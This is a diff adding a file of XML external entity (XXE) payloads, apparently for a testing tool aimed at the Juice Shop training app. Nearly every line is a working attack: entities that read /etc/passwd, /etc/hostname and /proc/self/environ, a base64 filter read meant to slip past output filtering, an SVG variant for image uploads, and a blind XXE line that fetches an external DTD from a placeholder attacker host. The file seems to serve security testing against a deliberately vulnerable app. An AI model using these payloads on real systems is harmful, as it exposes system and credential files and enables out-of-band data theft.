@@ -1,0 +1,18 @@
+# XXE payloads — file read, directory listing, blind (out-of-band).
+# Juice Shop: upload as a crafted .xml/.svg through a file-upload field (complaint or
+# profile picture), then read the echoed entity. Route the upload through the guarded
+# engine with --allow-state-changing.
+
+# --- direct file read ---
+<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>
+<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><root>&xxe;</root>
+<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///proc/self/environ">]><root>&xxe;</root>
+
+# --- base64-wrapped read (bypasses raw echo filtering) ---
+<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">]><root>&xxe;</root>
+
+# --- SVG wrapper (upload endpoints that accept images) ---
+<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><svg width="100" height="100" xmlns="http://www.w3.org/2000/svg"><text x="0" y="20">&xxe;</text></svg>
+
+# --- blind XXE: external DTD fetch (use a reachable listener URL) ---
+<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [<!ENTITY % ext SYSTEM "http://ATTACKER/x.dtd">%ext;]><root/>
